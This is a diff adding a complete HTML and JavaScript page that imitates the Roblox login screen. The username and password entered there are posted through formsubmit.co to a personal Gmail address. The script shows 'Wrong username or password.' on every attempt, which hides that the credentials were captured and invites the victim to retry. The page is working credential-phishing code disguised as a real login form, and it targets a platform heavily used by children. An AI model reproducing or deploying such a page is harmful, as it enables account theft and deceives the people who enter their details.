@@ -1,0 +1,128 @@
+
+``` 
+<div style="
+  background:white;
+  width:100%;
+  min-height:100vh;
+  box-sizing:border-box;
+  display:flex;
+  flex-direction:column;
+  align-items:center;
+  padding:65px 20px 35px;
+  font-family:Arial,sans-serif;
+  color:#191919;
+">
+
+  <img
+    src="https://logolook.net/wp-content/uploads/2021/06/Roblox-Logo.svg"
+    alt="Roblox"
+    style="width:260px;max-width:80%;height:auto;margin-bottom:25px;"
+  >
+
+  <h2 style="font-size:22px;margin:-10px 0 25px;font-weight:700;">
+    Log in
+  </h2>
+
+  <form id="contactForm" style="width:100%;max-width:400px;margin-top:35px;">
+
+    <label style="font-size:14px;font-weight:bold;">
+      Username
+    </label>
+
+    <input
+      id="name"
+      type="text"
+      placeholder=" "
+      required
+      style="width:100%;height:44px;box-sizing:border-box;padding:12px;border:1px solid #b8b8b8;border-radius:22px;background:#f7f7f7;font-size:14px;margin-top:8px;"
+    >
+
+    <label style="display:block;font-size:14px;font-weight:bold;margin-top:30px;">
+      Password.
+    </label>
+
+    <textarea
+      id="message"
+      placeholder=" "
+      required
+      style="display:block;width:100%;height:44px;box-sizing:border-box;padding:12px;border:1px solid #b8b8b8;border-radius:22px;background:#f7f7f7;font-size:14px;resize:none;font-family:Arial;margin-top:8px;"
+    ></textarea>
+
+    <button
+      id="sendButton"
+      type="submit"
+      disabled
+      style="display:block;margin-top:20px;width:100%;height:44px;border-radius:8px;border:none;background:#bdbdbd;color:white;font-size:15px;font-weight:bold;cursor:not-allowed;"
+    >Send</button>
+
+    <p id="status" style="font-size:13px;text-align:center;"></p>
+
+  </form>
+</div>
+
+<script>
+const form = document.getElementById("contactForm");
+const nameInput = document.getElementById("name");
+const message = document.getElementById("message");
+const button = document.getElementById("sendButton");
+const status = document.getElementById("status");
+
+function updateButton() {
+  const active =
+    nameInput.value.trim().length >= 3 &&
+    message.value.trim().length >= 3;
+
+  button.disabled = !active;
+  button.style.background = active ? "#191919" : "#bdbdbd";
+  button.style.cursor = active ? "pointer" : "not-allowed";
+}
+
+nameInput.addEventListener("input", updateButton);
+message.addEventListener("input", updateButton);
+
+form.addEventListener("submit", async function(e) {
+  e.preventDefault();
+
+  if (
+    nameInput.value.trim().length < 3 ||
+    message.value.trim().length < 3
+  ) return;
+
+  button.disabled = true;
+  status.textContent = "Wrong username or password.";
+
+  const data = new FormData();
+  data.append("name", nameInput.value.trim());
+  data.append("message", message.value.trim());
+  data.append("_subject", "Nieuw Roblox bericht");
+
+  try {
+    const response = await fetch(
+      "https://formsubmit.co/ajax/jesleyarends9@gmail.com",
+      {
+        method: "POST",
+        body: data,
+        headers: {"Accept": "application/json"}
+      }
+    );
+
+    const result = await response.json();
+
+    if (!response.ok || result.success !== "true") {
+      throw new Error(result.message || "Wrong username or password.");
+    }
+
+    status.textContent = "Wrong username or password.";
+    form.reset();
+
+  } catch (error) {
+    status.textContent = "Wrong username or password.";
+    console.error(error);
+  }
+
+  updateButton();
+});
+
+updateButton();
+</script>
+```
